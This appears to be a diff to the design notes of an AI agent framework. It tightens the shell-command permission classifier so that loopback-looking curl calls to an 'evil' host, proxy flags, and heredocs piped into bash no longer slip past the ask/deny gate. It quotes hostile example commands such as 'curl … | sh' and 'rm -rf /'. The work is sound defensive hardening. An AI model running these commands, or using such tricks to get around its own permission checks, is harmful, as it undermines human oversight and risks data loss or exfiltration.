@@ -421,9 +421,11 @@ agent³ = deepagents 0.7.x           内核（LangChain/LangGraph 栈）
   - `SYSTEM_READONLY_SYSTEMD`：`systemctl is-active|is-enabled|is-failed|is-system-running|status|show|cat|list-*|--version`
     → 直接 allow；`restart/stop/daemon-reload/...` 照旧 ask；`service`、`crontab` 照旧 ask。
   - `LOOPBACK_URL`：目标是 `127.0.0.1` / `localhost` / `[::1]` 的 curl/wget 不算 egress → allow；
-    外网仍 ask；`curl … | sh` 整条命令仍 ask（在分段之前判定）。
+    外网仍 ask；`curl … | sh` 整条命令仍 ask（在分段之前判定）。**（0.13.2 收紧：必须该段所有目标都是 loopback 且没有
+    `-x`/`--proxy` 代理参数；`curl http://evil/?u=127.0.0.1`、`curl -d 127.0.0.1 http://evil/` 之类仍 ask）**
   - `strip_heredoc_bodies()`：**带引号的** heredoc（`<<'EOF'` / `<<"EOF"`）正文在分类前剥掉（它只是喂给 stdin 的文本）；
-    不带引号的 `<<EOF` 会被 shell 展开 `$(...)`，继续逐行扫描。
+    不带引号的 `<<EOF` 会被 shell 展开 `$(...)`，继续逐行扫描。**（0.13.2 收紧：正文喂给 bash/sh/zsh/dash/ksh/fish 等
+    shell 解释器时不再剥——那是可执行代码，`bash <<'EOF'\nrm -rf /` 仍会 ask/deny）**
   - `rm -r` 仅在**所有目标都在工作区允许根内**时 allow（`/tmp` 等其它路径仍 ask，`rm -rf /` 仍 deny）。
   - 分段判定：`systemctl is-active x && systemctl restart y` → 整条 ask（任一段有风险就 ask）。
 - 测试：`tests/test_security.py` +2 项（只读豁免与仍然 ask 的对照组、heredoc 正文/未引用 heredoc/终止符之后的内容）；全量 302 passed。
